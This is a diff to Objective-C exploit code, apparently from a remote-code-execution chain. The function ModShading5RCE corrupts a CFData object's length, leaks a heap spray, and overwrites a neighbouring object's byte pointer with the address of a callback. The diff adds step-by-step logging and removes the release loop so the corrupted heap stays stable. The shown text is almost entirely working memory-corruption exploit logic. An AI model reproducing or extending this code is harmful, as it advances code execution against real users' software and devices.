@@ -604,14 +604,22 @@ NSString *ModShading5RCE(void) {
     AvePost([NSString stringWithFormat:@"112611 RCE VERDICT: LENGTH CORRUPTED via d0+%#llx "
               "-> CFDataGetLength=%ld", (unsigned long long)good_len_off,
               (long)CFDataGetLength(d0)]);
-    // Leak everything from here on: the victim's header is deliberately broken.
-    for (int i = 1; i < n; i++) { CFRelease(datas[i]); }
+    // Leak EVERYTHING from here on, and mark every step: the victim's header is
+    // deliberately broken, and the previous version released its neighbours and
+    // then wrote through the corrupted view - the run stopped dead right after
+    // the verdict with no marker to say which of the two it was.
+    AvePost(@"112611 RCE: step 2 - leaking the spray (no CFRelease at all)");
 
     // relative write: d0's byte view now spans d1's header
     int64_t delta = (int64_t)d1_addr - (int64_t)d0_bytes;
     uint8_t *target_ptr = (uint8_t *)(uintptr_t)(d0_bytes + delta + bytes_off);
+    AvePost([NSString stringWithFormat:@"112611 RCE: step 3 - raw write of &g_rce_cb to "
+              "d1+%#x (target=%#llx)", bytes_off, (unsigned long long)(uintptr_t)target_ptr]);
     uint64_t slot = (uint64_t)(uintptr_t)&g_rce_cb;
     memcpy(target_ptr, &slot, 8);
+    AvePost([NSString stringWithFormat:@"112611 RCE: step 4 - wrote; d1._bytes now %#llx "
+              "(want %#llx)", (unsigned long long)(uintptr_t)CFDataGetBytePtr(d1),
+              (unsigned long long)(uintptr_t)&g_rce_cb));
     if ((uintptr_t)CFDataGetBytePtr(d1) != (uintptr_t)&g_rce_cb) {
         AvePost(@"112611 RCE: d1._bytes redirect FAILED");
     } else {
